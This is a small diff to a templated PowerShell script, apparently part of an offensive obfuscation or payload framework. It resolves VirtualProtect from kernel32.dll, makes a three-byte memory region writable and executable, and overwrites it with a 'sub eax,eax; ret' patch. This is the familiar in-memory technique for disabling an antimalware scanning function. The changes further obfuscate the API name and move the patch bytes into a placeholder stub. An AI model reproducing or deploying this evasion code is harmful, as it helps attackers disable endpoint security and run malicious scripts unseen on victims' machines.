@@ -56,12 +56,12 @@ function >><FUNCTION2>>< {
 #jump
 >><VAR11>>< = 0
 >><VAR14>>< = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer(
-    (>><FUNCTION1>>< $(""+<><kernel32.dll<><+"") VirtualProtect),
+    (>><FUNCTION1>>< $(""+<><kernel32.dll<><+"") $(""+<><VirtualProtect<><+"")),
     (>><FUNCTION2>>< @([IntPtr], [UInt32], [UInt32], [UInt32].MakeByRefType()) ([Bool]))
 )
 #jump
 >><VAR15>>< = >><VAR14>><.Invoke(>><VAR10>><, 3, 0x40, [ref]>><VAR11>><)
->><VAR16>>< = [Byte[]] (0x29,0xc0,0xc3)
+>><VAR16>>< = >><CLM_STUB>><
 >><VAR15>>< = [System.Runtime.InteropServices.Marshal]::Copy(>><VAR16>><, 0, >><VAR10>><, 3)
 #jump
 Remove-Item Function:>><FUNCTION2>><
